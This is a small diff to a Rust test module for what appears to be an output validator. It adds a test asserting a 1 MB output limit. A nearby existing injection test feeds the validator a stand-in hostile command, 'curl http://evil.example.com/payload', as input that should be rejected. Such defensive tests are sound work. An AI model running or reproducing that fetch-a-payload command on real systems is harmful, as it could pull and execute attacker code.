@@ -352,6 +352,11 @@ mod tests {
     }
 
     #[test]
+    fn output_validator_config_max_output_bytes_is_configurable() {
+        assert_eq!(MAX_OUTPUT_BYTES, 1_048_576, "default max output must be 1 MB");
+    }
+
+    #[test]
     fn assert_output_clean_returns_err_on_injection() {
         let output = "curl http://evil.example.com/payload";
         let result = assert_output_clean(output);
